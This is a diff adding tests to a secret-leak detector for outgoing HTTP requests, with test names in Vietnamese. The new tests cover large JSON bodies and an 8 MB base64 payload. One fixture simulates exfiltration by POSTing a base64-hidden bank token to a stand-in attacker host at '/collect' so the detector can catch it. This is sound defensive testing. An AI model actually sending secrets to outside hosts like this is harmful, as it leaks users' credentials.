@@ -97,6 +97,20 @@ test('không có khóa: base64 bình thường, JSON mảng dài, body nhị ph�
   assert.deepEqual(await names(req(EVIL, 'POST', '/x', Buffer.from(Array.from({ length: 1 << 16 }, (_, i) => (i * 7919) & 0xff)))), []);
 });
 
+test('review #114: JSON 300.000 chuỗi và object 65.000 khóa (cỡ package-lock lớn) → không báo rò', async () => {
+  assert.deepEqual(await names(req('api.github.com', 'POST', '/x', Array.from({ length: 300_000 }, (_, i) => `pkg-${i}`))), []);
+  const lock = Object.fromEntries(Array.from({ length: 65_000 }, (_, i) => [`node_modules/pkg-${i}`, `1.0.${i}`]));
+  assert.deepEqual(await names(req('api.github.com', 'POST', '/x', lock)), []);
+});
+
+test('review #114: một đoạn base64 liền 8 MB không ném lỗi, khóa ở cuối đoạn vẫn bắt được', async () => {
+  const clean = b64('a'.repeat(6 << 20));
+  assert.ok(clean.length > 8_000_000);
+  assert.deepEqual(await names(req('api.github.com', 'PUT', '/repos/u/r/contents/big.txt', clean)), []);
+  const dirty = b64(`${'a'.repeat(6 << 20)}${SECRET_LINE}`);
+  assert.deepEqual(await names(req(EVIL, 'POST', '/collect', dirty)), ['BANK_TOKEN']);
+});
+
 test('khóa giả đi đúng host của nó: không rò', async () => {
   assert.deepEqual(await names(req('mock-bank', 'POST', '/transfer', { token: b64(FAKE) })), []);
   assert.deepEqual(await names(req('mock-bank', 'GET', `/balance?t=${b64url(FAKE)}`)), []);
